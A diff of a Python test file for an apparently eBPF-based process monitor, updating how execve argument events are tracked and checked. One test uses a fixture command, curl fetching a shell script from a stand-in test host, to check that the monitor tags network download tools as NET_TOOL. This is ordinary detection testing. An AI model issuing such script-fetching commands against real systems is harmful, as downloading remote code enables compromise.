@@ -104,7 +104,7 @@ def _motor(modo):
     m.modo = modo
     m.vigilancia = V.Vigilancia()
     m.eventos_perdidos = 0
-    m._args_pendentes = {}
+    m._execucoes = E.Execucoes()
     return E, m
 
 
@@ -182,10 +182,11 @@ def test_io_start_zerado_ao_abrir_a_janela():
 
 
 def test_execve_sem_memset_grande_e_com_contagem_de_argumentos():
-    corpo = _funcao(_c(), "int si_c_execve(")
+    corpo = _funcao(_c(), "int si_pede_execucao(")
     codigo = "\n".join(l for l in corpo.splitlines() if not l.strip().startswith("//"))
     assert "__builtin_memset" not in codigo
-    assert "if (lidos > 0) args_events.perf_submit" in corpo   # AUD-077
+    # AUD-077: an empty argv[1] does not discard the others. F-612: the request goes even without arguments.
+    assert "\n    args_events.perf_submit(ctx, ae, sizeof(*ae));" in corpo
 
 
 # ------------------------------------------------------------------------------
@@ -390,20 +391,22 @@ def test_medidas_da_janela_chegam_aos_modulos(monkeypatch):
 # AUD-077: heuristics with the arguments, visible arguments
 # ------------------------------------------------------------------------------
 class _ArgsEv(ctypes.Structure):
-    _fields_ = [("pid", ctypes.c_uint32), ("mais", ctypes.c_uint8),
-                ("args", ctypes.c_char * 192)]
+    _fields_ = [("pid", ctypes.c_uint32), ("uid", ctypes.c_uint32), ("quando", ctypes.c_uint64),
+                ("dirfd", ctypes.c_int32), ("via_fd", ctypes.c_uint8), ("mais", ctypes.c_uint8),
+                ("args", ctypes.c_char * 192), ("filename", ctypes.c_char * 256)]
 
 
 def test_argumentos_tardios_passam_pelas_heuristicas_uma_vez():
     """FAILS on 7263ddc: a short-lived curl lost NET_TOOL."""
     _E, m = _motor("hibrido")
-    ev = _ArgsEv(pid=300, mais=0)
+    ev = _ArgsEv(pid=300, mais=0, quando=5, filename=b"/usr/bin/curl")
     bruto = b"-s".ljust(48, b"\0") + b"http://x.test/a.sh"
     ctypes.memmove(ctypes.addressof(ev) + _ArgsEv.args.offset, bruto, len(bruto))
     m.backend = _backend_falso(ev)
     m.em_janela = True
     no = m.tree.nodes[300]
     no._exec_caminho = "/usr/bin/curl"
+    m._execucoes.executou(300, 6, "/usr/bin/curl", m._completa_processo(no, "/usr/bin/curl"))
     m._handle_args_event(ev)
     assert no.cmd == "/usr/bin/curl -s http://x.test/a.sh"
     assert "NET_TOOL" in no.context_tags
